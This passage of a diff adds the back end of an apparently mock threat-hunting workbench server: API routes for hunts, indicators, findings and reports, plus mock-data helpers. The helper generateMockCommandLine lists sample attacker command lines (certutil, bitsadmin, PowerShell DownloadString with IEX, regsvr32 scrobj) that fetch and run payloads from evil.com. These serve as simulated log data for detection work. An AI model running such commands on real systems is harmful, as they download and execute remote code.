+  1315→          author: body.author || 'anonymous',
+  1316→          executions: 0,
+  1317→          createdAt: new Date().toISOString()
+  1318→        };
+  1319→        savedQueries.push(newQuery);
+  1320→        return jsonResponse({ query: newQuery, message: 'Query saved successfully' }, 201, corsHeaders);
+  1321→      }
+  1322→
+  1323→      // Execute query (simulated)
+  1324→      if (path === '/api/queries/execute' && method === 'POST') {
+  1325→        const body = await req.json();
+  1326→        const queryId = body.queryId;
+  1327→        
+  1328→        if (queryId) {
+  1329→          const query = savedQueries.find(q => q.id === queryId);
+  1330→          if (query) {
+  1331→            query.executions++;
+  1332→            query.lastExecuted = new Date().toISOString();
+  1333→          }
+  1334→        }
+  1335→
+  1336→        // Simulate query results
+  1337→        const mockResults = generateMockQueryResults(body.query || '');
+  1338→        
+  1339→        return jsonResponse({
+  1340→          queryId: queryId,
+  1341→          query: body.query || '',
+  1342→          executedAt: new Date().toISOString(),
+  1343→          executionTimeMs: Math.floor(Math.random() * 2000) + 100,
+  1344→          resultCount: mockResults.length,
+  1345→          results: mockResults,
+  1346→          columns: Object.keys(mockResults[0] || {}),
+  1347→          message: 'Query executed successfully'
+  1348→        }, 200, corsHeaders);
+  1349→      }
+  1350→
+  1351→      // ===== INDICATORS API =====
+  1352→
+  1353→      // Get hunted indicators
+  1354→      if (path === '/api/indicators/hunt' && method === 'GET') {
+  1355→        const type = url.searchParams.get('type');
+  1356→        const status = url.searchParams.get('status');
+  1357→        let filteredIndicators = [...indicators];
+  1358→        
+  1359→        if (type) {
+  1360→          filteredIndicators = filteredIndicators.filter(i => i.type === type);
+  1361→        }
+  1362→        if (status) {
+  1363→          filteredIndicators = filteredIndicators.filter(i => i.status === status);
+  1364→        }
+  1365→
+  1366→        return jsonResponse({
+  1367→          indicators: filteredIndicators,
+  1368→          total: filteredIndicators.length,
+  1369→          types: {
+  1370→            ip: indicators.filter(i => i.type === 'ip').length,
+  1371→            domain: indicators.filter(i => i.type === 'domain').length,
+  1372→            hash: indicators.filter(i => i.type === 'hash').length,
+  1373→            url: indicators.filter(i => i.type === 'url').length,
+  1374→            email: indicators.filter(i => i.type === 'email').length,
+  1375→            pattern: indicators.filter(i => i.type === 'pattern').length,
+  1376→            yara: indicators.filter(i => i.type === 'yara').length
+  1377→          },
+  1378→          severities: {
+  1379→            critical: indicators.filter(i => i.severity === 'critical').length,
+  1380→            high: indicators.filter(i => i.severity === 'high').length,
+  1381→            medium: indicators.filter(i => i.severity === 'medium').length,
+  1382→            low: indicators.filter(i => i.severity === 'low').length,
+  1383→            info: indicators.filter(i => i.severity === 'info').length
+  1384→          }
+  1385→        }, 200, corsHeaders);
+  1386→      }
+  1387→
+  1388→      // Add indicator
+  1389→      if (path === '/api/indicators/add' && method === 'POST') {
+  1390→        const body = await req.json();
+  1391→        const newIndicator: Indicator = {
+  1392→          id: generateId('ioc'),
+  1393→          type: body.type || 'ip',
+  1394→          value: body.value || '',
+  1395→          description: body.description || '',
+  1396→          source: body.source || 'Manual',
+  1397→          sourceHunt: body.sourceHunt,
+  1398→          confidence: body.confidence || 50,
+  1399→          severity: body.severity || 'medium',
+  1400→          status: 'new',
+  1401→          tags: body.tags || [],
+  1402→          firstSeen: new Date().toISOString(),
+  1403→          lastSeen: new Date().toISOString(),
+  1404→          context: body.context || {}
+  1405→        };
+  1406→        indicators.push(newIndicator);
+  1407→        return jsonResponse({ indicator: newIndicator, message: 'Indicator added successfully' }, 201, corsHeaders);
+  1408→      }
+  1409→
+  1410→      // ===== TTPs API =====
+  1411→
+  1412→      // Get all TTPs
+  1413→      if (path === '/api/ttps' && method === 'GET') {
+  1414→        const tactic = url.searchParams.get('tactic');
+  1415→        let filteredTTPs = [...ttps];
+  1416→        
+  1417→        if (tactic) {
+  1418→          filteredTTPs = filteredTTPs.filter(t => t.tactic.toLowerCase() === tactic.toLowerCase());
+  1419→        }
+  1420→
+  1421→        return jsonResponse({
+  1422→          ttps: filteredTTPs,
+  1423→          total: filteredTTPs.length,
+  1424→          tactics: [...new Set(ttps.map(t => t.tactic))],
+  1425→          tacticIds: [...new Set(ttps.map(t => t.tacticId))]
+  1426→        }, 200, corsHeaders);
+  1427→      }
+  1428→
+  1429→      // Get TTP details with queries
+  1430→      const ttpDetailMatch = path.match(/^\/api\/ttps\/([^/]+)$/);
+  1431→      if (ttpDetailMatch && method === 'GET') {
+  1432→        const ttpId = ttpDetailMatch[1];
+  1433→        const ttp = ttps.find(t => t.id === ttpId || t.techniqueId === ttpId);
+  1434→        
+  1435→        if (!ttp) {
+  1436→          return errorResponse('TTP not found', 404);
+  1437→        }
+  1438→
+  1439→        const relatedHypotheses = hypotheses.filter(h => h.techniqueId === ttp.techniqueId);
+  1440→        const relatedIndicators = indicators.filter(i => i.tags.some(tag => 
+  1441→          ttp.name.toLowerCase().includes(tag.toLowerCase()) || 
+  1442→          tag.toLowerCase().includes(ttp.name.split(' ')[0].toLowerCase())
+  1443→        ));
+  1444→
+  1445→        return jsonResponse({
+  1446→          ...ttp,
+  1447→          relatedHypotheses,
+  1448→          relatedIndicators,
+  1449→          mitigationStrategies: getMitigationStrategies(ttp.techniqueId),
+  1450→          detectionOpportunities: getDetectionOpportunities(ttp.techniqueId)
+  1451→        }, 200, corsHeaders);
+  1452→      }
+  1453→
+  1454→      // ===== DATA SOURCES API =====
+  1455→
+  1456→      // Get available data sources
+  1457→      if (path === '/api/data-sources' && method === 'GET') {
+  1458→        return jsonResponse({
+  1459→          sources: dataSources,
+  1460→          total: dataSources.length,
+  1461→          statusSummary: {
+  1462→            connected: dataSources.filter(d => d.status === 'connected').length,
+  1463→            disconnected: dataSources.filter(d => d.status === 'disconnected').length,
+  1464→            error: dataSources.filter(d => d.status === 'error').length,
+  1465→            configuring: dataSources.filter(d => d.status === 'configuring').length
+  1466→          },
+  1467→          types: [...new Set(dataSources.map(d => d.type))],
+  1468→          totalRecords: dataSources.reduce((sum, d) => sum + d.recordCount, 0)
+  1469→        }, 200, corsHeaders);
+  1470→      }
+  1471→
+  1472→      // Connect data source
+  1473→      if (path === '/api/data-sources/connect' && method === 'POST') {
+  1474→        const body = await req.json();
+  1475→        const newSource: DataSource = {
+  1476→          id: generateId('ds'),
+  1477→          name: body.name || 'New Data Source',
+  1478→          type: body.type || 'windows_event',
+  1479→          status: 'configuring',
+  1480→          connectionString: body.connectionString || '',
+  1481→          lastSync: null,
+  1482→          recordCount: 0,
+  1483→          capabilities: body.capabilities || [],
+  1484→          retentionDays: body.retentionDays || 30
+  1485→        };
+  1486→        dataSources.push(newSource);
+  1487→        
+  1488→        // Simulate connection success after delay
+  1489→        setTimeout(() => {
+  1490→          const idx = dataSources.findIndex(d => d.id === newSource.id);
+  1491→          if (idx !== -1) {
+  1492→            dataSources[idx].status = 'connected';
+  1493→            dataSources[idx].lastSync = new Date().toISOString();
+  1494→            dataSources[idx].recordCount = Math.floor(Math.random() * 10000000);
+  1495→          }
+  1496→        }, 2000);
+  1497→
+  1498→        return jsonResponse({ source: newSource, message: 'Data source connection initiated' }, 201, corsHeaders);
+  1499→      }
+  1500→
+  1501→      // ===== FINDINGS API =====
+  1502→
+  1503→      // Get hunt findings
+  1504→      if (path === '/api/findings' && method === 'GET') {
+  1505→        const huntId = url.searchParams.get('huntId');
+  1506→        const severity = url.searchParams.get('severity');
+  1507→        const status = url.searchParams.get('status');
+  1508→        let filteredFindings = [...findings];
+  1509→        
+  1510→        if (huntId) {
+  1511→          filteredFindings = filteredFindings.filter(f => f.huntId === huntId);
+  1512→        }
+  1513→        if (severity) {
+  1514→          filteredFindings = filteredFindings.filter(f => f.severity === severity);
+  1515→        }
+  1516→        if (status) {
+  1517→          filteredFindings = filteredFindings.filter(f => f.status === status);
+  1518→        }
+  1519→
+  1520→        return jsonResponse({
+  1521→          findings: filteredFindings,
+  1522→          total: filteredFindings.length,
+  1523→          summary: {
+  1524→            bySeverity: {
+  1525→              critical: findings.filter(f => f.severity === 'critical').length,
+  1526→              high: findings.filter(f => f.severity === 'high').length,
+  1527→              medium: findings.filter(f => f.severity === 'medium').length,
+  1528→              low: findings.filter(f => f.severity === 'low').length,
+  1529→              info: findings.filter(f => f.severity === 'info').length
+  1530→            },
+  1531→            byStatus: {
+  1532→              new: findings.filter(f => f.status === 'new').length,
+  1533→              investigating: findings.filter(f => f.status === 'investigating').length,
+  1534→              confirmed: findings.filter(f => f.status === 'confirmed').length,
+  1535→              false_positive: findings.filter(f => f.status === 'false_positive').length,
+  1536→              remediated: findings.filter(f => f.status === 'remediated').length
+  1537→            }
+  1538→          }
+  1539→        }, 200, corsHeaders);
+  1540→      }
+  1541→
+  1542→      // Create finding
+  1543→      if (path === '/api/findings/create' && method === 'POST') {
+  1544→        const body = await req.json();
+  1545→        const newFinding: Finding = {
+  1546→          id: generateId('find'),
+  1547→          huntId: body.huntId || '',
+  1548→          title: body.title || 'Untitled Finding',
+  1549→          description: body.description || '',
+  1550→          severity: body.severity || 'medium',
+  1551→          category: body.category || 'General',
+  1552→          status: 'new',
+  1553→          indicators: body.indicators || [],
+  1554→          artifacts: body.artifacts || [],
+  1555→          evidence: body.evidence || [],
+  1556→          assignedTo: body.assignedTo,
+  1557→          createdAt: new Date().toISOString(),
+  1558→          updatedAt: new Date().toISOString()
+  1559→        };
+  1560→        findings.push(newFinding);
+  1561→        
+  1562→        // Update hunt findings count
+  1563→        if (body.huntId) {
+  1564→          const hunt = hunts.find(h => h.id === body.huntId);
+  1565→          if (hunt) {
+  1566→            hunt.findings++;
+  1567→          }
+  1568→        }
+  1569→
+  1570→        return jsonResponse({ finding: newFinding, message: 'Finding logged successfully' }, 201, corsHeaders);
+  1571→      }
+  1572→
+  1573→      // ===== REPORTS API =====
+  1574→
+  1575→      // Generate hunt report
+  1576→      if (path === '/api/reports/hunt' && method === 'GET') {
+  1577→        const huntId = url.searchParams.get('huntId');
+  1578→        
+  1579→        if (!huntId) {
+  1580→          return errorResponse('huntId parameter required', 400);
+  1581→        }
+  1582→
+  1583→        const hunt = hunts.find(h => h.id === huntId);
+  1584→        if (!hunt) {
+  1585→          return errorResponse('Hunt not found', 404);
+  1586→        }
+  1587→
+  1588→        const huntFindings = findings.filter(f => f.huntId === huntId);
+  1589→        const huntIndicators = indicators.filter(i => i.sourceHunt === huntId);
+  1590→        const huntNotes = notes.filter(n => n.huntId === huntId);
+  1591→
+  1592→        return jsonResponse({
+  1593→          reportId: generateId('report'),
+  1594→          generatedAt: new Date().toISOString(),
+  1595→          hunt: {
+  1596→            ...hunt,
+  1597→            duration: calculateDuration(hunt.createdAt, hunt.completedAt || new Date().toISOString())
+  1598→          },
+  1599→          executiveSummary: generateExecutiveSummary(hunt, huntFindings, huntIndicators),
+  1600→          findings: {
+  1601→            total: huntFindings.length,
+  1602→            items: huntFindings,
+  1603→            bySeverity: groupBy(huntFindings, 'severity')
+  1604→          },
+  1605→          indicators: {
+  1606→            total: huntIndicators.length,
+  1607→            items: huntIndicators,
+  1608→            byType: groupBy(huntIndicators, 'type')
+  1609→          },
+  1610→          timeline: generateTimeline(hunt, huntFindings, huntNotes),
+  1611→          recommendations: generateRecommendations(hunt, huntFindings),
+  1612→          nextSteps: generateNextSteps(hunt.status)
+  1613→        }, 200, corsHeaders);
+  1614→      }
+  1615→
+  1616→      // ===== ANALYTICS API =====
+  1617→
+  1618→      // Hunting dashboard analytics
+  1619→      if (path === '/api/analytics/dashboard' && method === 'GET') {
+  1620→        const period = url.searchParams.get('period') || '30d';
+  1621→
+  1622→        return jsonResponse({
+  1623→          period,
+  1624→          generatedAt: new Date().toISOString(),
+  1625→          overview: {
+  1626→            totalHunts: hunts.length,
+  1627→            activeHunts: hunts.filter(h => h.status === 'active').length,
+  1628→            completedHunts: hunts.filter(h => h.status === 'completed').length,
+  1629→            totalFindings: findings.length,
+  1630→            criticalFindings: findings.filter(f => f.severity === 'critical').length,
+  1631→            totalIndicators: indicators.length,
+  1632→            confirmedIndicators: indicators.filter(i => i.status === 'confirmed').length,
+  1633→            totalQueries: savedQueries.reduce((sum, q) => sum + q.executions, 0)
+  1634→          },
+  1635→          huntingEffectiveness: {
+  1636→            validationRate: Math.round((hypotheses.filter(h => h.status === 'validated').length / hypotheses.filter(h => h.status !== 'draft').length) * 100) || 0,
+  1637→            averageConfidence: Math.round(hypotheses.reduce((sum, h) => sum + h.confidence, 0) / hypotheses.length),
+  1638→            findingsPerHunt: Math.round(findings.length / hunts.filter(h => h.status !== 'planning').length * 10) / 10,
+  1639→            timeToFirstFinding: '4.2 hours (average)'
+  1640→          },
+  1641→          topTactics: getTopTactics(),
+  1642→          dataSourceCoverage: getDataSourceCoverage(),
+  1643→          hunterActivity: getHunterActivity(),
+  1644→          trendData: generateTrendData(period),
+  1645→          techniqueCoverage: getTechniqueCoverage()
+  1646→        }, 200, corsHeaders);
+  1647→      }
+  1648→
+  1649→      // ===== BOOKMARKS API =====
+  1650→
+  1651→      // Get bookmarks
+  1652→      if (path === '/api/bookmarks' && method === 'GET') {
+  1653→        const userId = url.searchParams.get('userId');
+  1654→        let filteredBookmarks = [...bookmarks];
+  1655→        
+  1656→        if (userId) {
+  1657→          filteredBookmarks = filteredBookmarks.filter(b => b.userId === userId);
+  1658→        }
+  1659→
+  1660→        return jsonResponse({
+  1661→          bookmarks: filteredBookmarks,
+  1662→          total: filteredBookmarks.length
+  1663→        }, 200, corsHeaders);
+  1664→      }
+  1665→
+  1666→      // Add bookmark
+  1667→      if (path === '/api/bookmarks/add' && method === 'POST') {
+  1668→        const body = await req.json();
+  1669→        const newBookmark: Bookmark = {
+  1670→          id: generateId('bm'),
+  1671→          userId: body.userId || 'anonymous',
+  1672→          itemType: body.itemType,
+  1673→          itemId: body.itemId,
+  1674→          note: body.note || '',
+  1675→          createdAt: new Date().toISOString()
+  1676→        };
+  1677→        bookmarks.push(newBookmark);
+  1678→        return jsonResponse({ bookmark: newBookmark, message: 'Bookmark added successfully' }, 201, corsHeaders);
+  1679→      }
+  1680→
+  1681→      // ===== COLLABORATION API =====
+  1682→
+  1683→      // Get shared notes
+  1684→      if (path === '/api/collaboration/notes' && method === 'GET') {
+  1685→        const huntId = url.searchParams.get('huntId');
+  1686→        let filteredNotes = [...notes];
+  1687→        
+  1688→        if (huntId) {
+  1689→          filteredNotes = filteredNotes.filter(n => n.huntId === huntId);
+  1690→        }
+  1691→
+  1692→        return jsonResponse({
+  1693→          notes: filteredNotes,
+  1694→          total: filteredNotes.length,
+  1695→          contributors: [...new Set(filteredNotes.map(n => n.author))]
+  1696→        }, 200, corsHeaders);
+  1697→      }
+  1698→
+  1699→      // Add note
+  1700→      if (path === '/api/collaboration/note' && method === 'POST') {
+  1701→        const body = await req.json();
+  1702→        const newNote: Note = {
+  1703→          id: generateId('note'),
+  1704→          huntId: body.huntId,
+  1705→          author: body.author || 'anonymous',
+  1706→          content: body.content || '',
+  1707→          createdAt: new Date().toISOString(),
+  1708→          updatedAt: new Date().toISOString(),
+  1709→          mentions: extractMentions(body.content || ''),
+  1710→          attachments: body.attachments || []
+  1711→        };
+  1712→        notes.push(newNote);
+  1713→        return jsonResponse({ note: newNote, message: 'Note added successfully' }, 201, corsHeaders);
+  1714→      }
+  1715→
+  1716→      // ===== TEMPLATES API =====
+  1717→
+  1718→      // Get hunt templates
+  1719→      if (path === '/api/templates' && method === 'GET') {
+  1720→        const category = url.searchParams.get('category');
+  1721→        const difficulty = url.searchParams.get('difficulty');
+  1722→        let filteredTemplates = [...templates];
+  1723→        
+  1724→        if (category) {
+  1725→          filteredTemplates = filteredTemplates.filter(t => t.category === category);
+  1726→        }
+  1727→        if (difficulty) {
+  1728→          filteredTemplates = filteredTemplates.filter(t => t.difficulty === difficulty);
+  1729→        }
+  1730→
+  1731→        return jsonResponse({
+  1732→          templates: filteredTemplates,
+  1733→          total: filteredTemplates.length,
+  1734→          categories: [...new Set(templates.map(t => t.category))],
+  1735→          difficulties: ['beginner', 'intermediate', 'advanced', 'expert']
+  1736→        }, 200, corsHeaders);
+  1737→      }
+  1738→
+  1739→      // Default 404
+  1740→      return errorResponse('Endpoint not found', 404);
+  1741→
+  1742→    } catch (error) {
+  1743→      console.error('Error processing request:', error);
+  1744→      return errorResponse('Internal server error', 500);
+  1745→    }
+  1746→  }
+  1747→});
+  1748→
+  1749→console.log(`
+  1750→╔═══════════════════════════════════════════════════════════════╗
+  1751→║                                                               ║
+  1752→║   🎯 THREAT HUNTING WORKBENCH                                ║
+  1753→║   ─────────────────────────────────────                       ║
+  1754→║   Proactive Threat Hunting & Hypothesis-Driven Investigation ║
+  1755→║                                                               ║
+  1756→║   📍 Server running at: http://localhost:${PORT}               ║
+  1757→║   🔍 Endpoints: ${Object.keys(server).length}+ API routes                          ║
+  1758→║   📊 Data Sources: ${dataSources.filter(d => d.status === 'connected').length} connected                        ║
+  1759→║   🎯 Active Hunts: ${hunts.filter(h => h.status === 'active').length}                                   ║
+  1760→║                                                               ║
+  1761→╚═══════════════════════════════════════════════════════════════╝
+  1762→`);
+  1763→
+  1764→// ===== HELPER FUNCTIONS FOR MOCK DATA GENERATION =====
+  1765→
+  1766→function generateMockQueryResults(query: string): Record<string, unknown>[] {
+  1767→  const numResults = Math.floor(Math.random() * 20) + 5;
+  1768→  const results: Record<string, unknown>[] = [];
+  1769→  
+  1770→  for (let i = 0; i < numResults; i++) {
+  1771→    results.push({
+  1772→      _id: `result-${i}`,
+  1773→      timestamp: new Date(Date.now() - Math.floor(Math.random() * 86400000 * 7)).toISOString(),
+  1774→      hostname: `WS-${String(Math.floor(Math.random() * 200)).padStart(4, '0')}`,
+  1775→      username: [`admin`, `jsmith`, `jdoe`, `svc_account`, `backup_admin`][Math.floor(Math.random() * 5)],
+  1776→      processName: [`powershell.exe`, `cmd.exe`, `wscript.exe`, `certutil.exe`, `bitsadmin.exe`][Math.floor(Math.random() * 5)],
+  1777→      commandLine: generateMockCommandLine(),
+  1778→      eventId: [1, 10, 4688, 4656, 4104][Math.floor(Math.random() * 5)],
+  1779→      severity: ['info', 'low', 'medium', 'high', 'critical'][Math.floor(Math.random() * 5)],
+  1780→      score: Math.floor(Math.random() * 100)
+  1781→    });
+  1782→  }
+  1783→  
+  1784→  return results;
+  1785→}
+  1786→
+  1787→function generateMockCommandLine(): string {
+  1788→  const templates = [
+  1789→    'powershell.exe -NoP -NonI -W Hidden -Enc JABjAD0gIgB...',
+  1790→    'cmd.exe /c "whoami /all > %TEMP%\\out.txt"',
+  1791→    'certutil -urlcache -split -f http://evil.com/payload.dll %TEMP%\\update.dll',
+  1792→    'bitsadmin /transfer job /download /priority high http://evil.com/file.exe C:\\Users\\admin\\file.exe',
+  1793→    'powershell -c "(New-Object Net.WebClient).DownloadString(\'http://evil.com/script.ps1\') | IEX"',
+  1794→    'wscript.exe //nologo //B C:\\Users\\admin\\AppData\\Local\\Temp\\payload.vbs',
+  1795→    'regsvr32.exe /s /u /i:http://evil.com payload.sct scrobj.dll',
+  1796→    'rundll32.exe javascript:"\\..\\mshtml,RunHTMLApplication ..."'
+  1797→  ];
+  1798→  return templates[Math.floor(Math.random() * templates.length)];
+  1799→}
+  1800→
+  1801→function getMitigationStrategies(techniqueId: string): string[] {
+  1802→  const strategies: Record<string, string[]> = {
+  1803→    'T1059.001': [
+  1804→      'Implement Application Control to prevent unauthorized PowerShell execution',
+  1805→      'Enable Constrained Language Mode for PowerShell',
+  1806→      'Deploy AMSI (Antimalware Scan Interface) integration',
+  1807→      'Monitor and block encoded command arguments'
+  1808→    ],
+  1809→    'T1003.001': [
+  1810→      'Enable Windows Defender Credential Guard',
+  1811→      'Implement PPL (Protected Process Light) for LSASS',
+  1812→      'Monitor for LSASS handle access with Sysmon Event ID 10',
+  1813→      'Restrict administrative privileges'
+  1814→    ],
+  1815→    'T1021.002': [
+  1816→      'Segment networks to limit lateral movement paths',
+  1817→      'Implement LAPS for unique local administrator passwords',
+  1818→      'Monitor and alert on unusual SMB connections',
+  1819→      'Disable SMBv1 and consider blocking admin shares'
+  1820→    ]
+  1821→  };
+  1822→  return strategies[techniqueId] || ['Implement defense-in-depth strategy', 'Enable comprehensive logging', 'Deploy EDR solution'];
+  1823→}
+  1824→
+  1825→function getDetectionOpportunities(techniqueId: string): string[] {
+  1826→  const opportunities: Record<string, string[]> = {
+  1827→    'T1059.001': [
+  1828→      'PowerShell Script Block Logging (Event ID 4104)',
+  1829→      'Process creation with encoded commands',
+  1830→      'Network connections from powershell.exe',
+  1831→      'Module loads for .NET assemblies'
+  1832→    ],
+  1833→    'T1003.001': [
+  1834→      'Sysmon Event ID 10 (Process Access)',
+  1835→      'Event ID 4656 (Handle to an object requested)',
+  1836→      'EDR alerts for LSASS access',
+  1837→      'Memory scan for known dump tools'
+  1838→    ]
+  1839→  };
+  1840→  return opportunities[techniqueId] || ['Enable comprehensive audit logging', 'Deploy behavioral EDR rules'];
+  1841→}
+  1842→
+  1843→function calculateDuration(start: string, end: string): string {
+  1844→  const diff = new Date(end).getTime() - new Date(start).getTime();
+  1845→  const hours = Math.floor(diff / 3600000);
+  1846→  const minutes = Math.floor((diff % 3600000) / 60000);
+  1847→  return `${hours}h ${minutes}m`;
+  1848→}
+  1849→
+  1850→function generateExecutiveSummary(hunt: Hunt, huntFindings: Finding[], huntIndicators: Indicator[]): string {
+  1851→  const criticalCount = huntFindings.filter(f => f.severity === 'critical').length;
+  1852→  const confirmedIOCs = huntIndicators.filter(i => i.status === 'confirmed').length;
+  1853→  
+  1854→  return `Hunt "${hunt.name}" (${hunt.status}) identified ${huntFindings.length} findings including ${criticalCount} critical issues. ${confirmedIOCs} IOCs were confirmed and should be blocked immediately. The investigation revealed evidence of ${hunt.tags.slice(0, 3).join(', ')} activity requiring immediate attention.`;
+  1855→}
+  1856→
+  1857→function groupBy<T>(array: T[], key: keyof T): Record<string, number> {
+  1858→  return array.reduce((acc, item) => {
+  1859→    const val = String(item[key]);
+  1860→    acc[val] = (acc[val] || 0) + 1;
+  1861→    return acc;
+  1862→  }, {} as Record<string, number>);
+  1863→}
+  1864→
+  1865→function generateTimeline(hunt: Hunt, huntFindings: Finding[], huntNotes: Note[]): object[] {
+  1866→  const timeline = [
+  1867→    { timestamp: hunt.createdAt, event: 'Hunt started', type: 'milestone' },
+  1868→    ...huntFindings.map(f => ({ timestamp: f.createdAt, event: `Finding: ${f.title}`, type: 'finding', severity: f.severity })),
+  1869→    ...huntNotes.map(n => ({ timestamp: n.createdAt, event: `Note by ${n.author}`, type: 'note' }))
+  1870→  ];
+  1871→  
+  1872→  if (hunt.completedAt) {
+  1873→    timeline.push({ timestamp: hunt.completedAt, event: 'Hunt completed', type: 'milestone' });
+  1874→  }
+  1875→  
+  1876→  return timeline.sort((a, b) => new Date(a.timestamp).getTime() - new Date(b.timestamp).getTime());
+  1877→}
+  1878→
+  1879→function generateRecommendations(hunt: Hunt, huntFindings: Finding[]): string[] {
+  1880→  const recommendations: string[] = [];
+  1881→  
+  1882→  if (huntFindings.some(f => f.severity === 'critical')) {
+  1883→    recommendations.push('Immediately isolate affected systems and initiate incident response procedures');
+  1884→  }
+  1885→  
+  1886→  if (huntFindings.some(f => f.category === 'Persistence')) {
+  1887→    recommendations.push('Review and harden persistence mechanisms across the environment');
+  1888→  }
+  1889→  
+  1890→  recommendations.push('Update detection rules based on newly discovered indicators');
+  1891→  recommendations.push('Conduct threat hunting follow-up on related attack vectors');
+  1892→  recommendations.push('Document lessons learned and add to knowledge base');
+  1893→  
+  1894→  return recommendations;
+  1895→}
+  1896→
+  1897→function generateNextSteps(status: string): string[] {
+  1898→  switch (status) {
+  1899→    case 'active':
+  1900→      return ['Continue executing hunt queries', 'Analyze pending findings', 'Correlate with threat intelligence'];
+  1901→    case 'completed':
+  1902→      return ['Generate final report', 'Archive artifacts and evidence', 'Schedule follow-up hunt'];
+  1903→    case 'paused':
+  1904→      return ['Review hunt progress', 'Assess resource requirements', 'Decide whether to resume or close'];
+  1905→    default:
+  1906→      return ['Define hunt scope', 'Select appropriate queries', 'Assign hunters'];
+  1907→  }
+  1908→}
+  1909→
+  1910→function getTopTactics(): object[] {
+  1911→  return [
+  1912→    { tactic: 'Execution', count: 28, percentage: 35 },
+  1913→    { tactic: 'Credential Access', count: 18, percentage: 22 },
+  1914→    { tactic: 'Lateral Movement', count: 15, percentage: 19 },
+  1915→    { tactic: 'Persistence', count: 12, percentage: 15 },
+  1916→    { tactic: 'Command and Control', count: 7, percentage: 9 }
+  1917→  ];
+  1918→}
+  1919→
+  1920→function getDataSourceCoverage(): object[] {
+  1921→  return dataSources.map(ds => ({
+  1922→    name: ds.name,
+  1923→    status: ds.status,
+  1924→    records: ds.recordCount,
+  1925→    lastSync: ds.lastSync,
+  1926→    coverage: Math.min(100, Math.round(ds.recordCount / 100000))
+  1927→  }));
+  1928→}
+  1929→
+  1930→function getHunterActivity(): object[] {
+  1931→  return [
+  1932→    { hunter: 'hunter-1', huntsActive: 2, findingsCreated: 8, queriesExecuted: 45, lastActivity: '2 hours ago' },
+  1933→    { hunter: 'hunter-2', huntsActive: 2, findingsCreated: 5, queriesExecuted: 38, lastActivity: '1 hour ago' },
+  1934→    { hunter: 'hunter-3', huntsActive: 0, findingsCreated: 3, queriesExecuted: 22, lastActivity: '3 days ago' }
+  1935→  ];
+  1936→}
+  1937→
+  1938→function generateTrendData(period: string): object[] {
+  1939→  const days = period === '7d' ? 7 : period === '30d' ? 30 : 90;
+  1940→  const trend = [];
+  1941→  
+  1942→  for (let i = days; i >= 0; i--) {
+  1943→    const date = new Date();
+  1944→    date.setDate(date.getDate() - i);
+  1945→    trend.push({
+  1946→      date: date.toISOString().split('T')[0],
+  1947→      huntsStarted: Math.floor(Math.random() * 3),
+  1948→      huntsCompleted: Math.floor(Math.random() * 2),
+  1949→      findingsCreated: Math.floor(Math.random() * 5),
+  1950→      indicatorsAdded: Math.floor(Math.random() * 4)
+  1951→    });
+  1952→  }
+  1953→  
+  1954→  return trend;
+  1955→}
+  1956→
+  1957→function getTechniqueCoverage(): object[] {
+  1958→  return [
+  1959→    { technique: 'T1059.001 (PowerShell)', covered: true, detectionQuality: 'high', queries: 5 },
+  1960→    { technique: 'T1003.001 (LSASS)', covered: true, detectionQuality: 'high', queries: 4 },
+  1961→    { technique: 'T1021.002 (SMB)', covered: true, detectionQuality: 'medium', queries: 3 },
+  1962→    { technique: 'T1071.001 (HTTP C2)', covered: true, detectionQuality: 'medium', queries: 3 },
+  1963→    { technique: 'T1547.001 (Run Keys)', covered: true, detectionQuality: 'high', queries: 4 },
+  1964→    { technique: 'T1048.003 (DNS Exfil)', covered: false, detectionQuality: null, queries: 0 },
+  1965→    { technique: 'T1218.010 (Regsvr32)', covered: true, detectionQuality: 'low', queries: 2 },
+  1966→    { technique: 'T1562.001 (Defenses)', covered: true, detectionQuality: 'medium', queries: 3 }
+  1967→  ];
+  1968→}
+  1969→
+  1970→function extractMentions(content: string): string[] {
+  1971→  const mentionRegex = /@(\w+)/g;
+  1972→  const mentions: string[] = [];
+  1973→  let match;
+  1974→  while ((match = mentionRegex.exec(content)) !== null) {
+  1975→    mentions.push(match[1]);
+  1976→  }
+  1977→  return [...new Set(mentions)];
+  1978→}
+  1979→
+  1980→export { server };
+  1981→
